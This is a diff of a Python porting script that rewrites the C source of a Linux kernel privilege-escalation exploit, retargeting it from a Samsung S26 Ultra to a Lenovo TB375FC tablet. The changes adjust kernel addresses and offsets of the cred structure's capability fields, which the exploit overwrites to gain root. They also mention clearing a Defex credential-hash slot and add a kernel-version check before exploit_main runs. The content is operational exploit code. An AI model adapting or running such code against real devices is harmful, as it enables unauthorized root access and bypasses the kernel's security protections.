@@ -39,8 +39,12 @@ rep('if (u64(p, 8) == 0xffffffc008b81204ULL + g_slide) {',
     'if (0) {\n        /* Lenovo: no kfree diagnostic site */')
 rep('static const unsigned long long zoff[5] = { 0x08, 0x10, 0x18, 0x20, 0x28 };',
     'static const unsigned long long zoff[5] = { 0x04, 0x0c, 0x14, 0x1c, 0x24 };')
+rep('static const unsigned long long foff[10] = {',
+    'unsigned long long foff[10] = {')
 rep('0x30, 0x32, 0x38, 0x3a, 0x40, 0x42, 0x48, 0x4a, 0x50, 0x52',
-    '0x28, 0x2a, 0x30, 0x32, 0x38, 0x3a, 0x40, 0x42, 0x48, 0x4a')
+    'CRED_CAP_INH, CRED_CAP_INH + 2, CRED_CAP_PRM, CRED_CAP_PRM + 2,\n'
+    '                CRED_CAP_EFF, CRED_CAP_EFF + 2, CRED_CAP_BSET, CRED_CAP_BSET + 2,\n'
+    '                CRED_CAP_AMB, CRED_CAP_AMB + 2')
 rep('/* Clear Defex PED creds_fast_hash slot for victim tgid (S26U). */',
     '/* Optional creds_fast_hash slot clear (not present on Lenovo). */')
 # main-path (non-ROOTW) caps stores: Lenovo cred cap fields are at 0x28..0x48
@@ -49,7 +53,16 @@ rep('build_fixed(buf, cred + 0x42, value);', 'build_fixed(buf, cred + 0x3a, valu
 rep('build_fixed(buf, cred + 0x46, value);', 'build_fixed(buf, cred + 0x3e, value);')
 rep('s26u_profile_init();', 'lenovo_profile_init();')
 rep('/* Derived by poc/99491/derive_s26u.py from out/s26ultra. */',
-    '/* Lenovo TB375FC 6.1.172 kernel constants (see lenovo_constants.h). */')
+    '/* Kernel offsets come from the profile (see lenovo_runtime.h). */')
+# Refuse to touch the kernel unless the profile release matches uname -r.
+rep('lenovo_profile_init();\n    int r = exploit_main(argc, argv);',
+    'lenovo_profile_init();\n'
+    '    if (lenovo_profile_check_kernel() != 0) {\n'
+    '        printf("ROOT FAIL\\n");\n'
+    '        fflush(stdout);\n'
+    '        return 2;\n'
+    '    }\n'
+    '    int r = exploit_main(argc, argv);')
 # debug-only paths: report Lenovo cred size (176) instead of S25 (184)
 rep('if (!strstr(line, "bytes_req=184"))', 'if (!strstr(line, "bytes_req=176"))')
 rep('if (strstr(tl, "bytes_req=184") ||\n                        strstr(tl, "bytes_req=1592") ||',
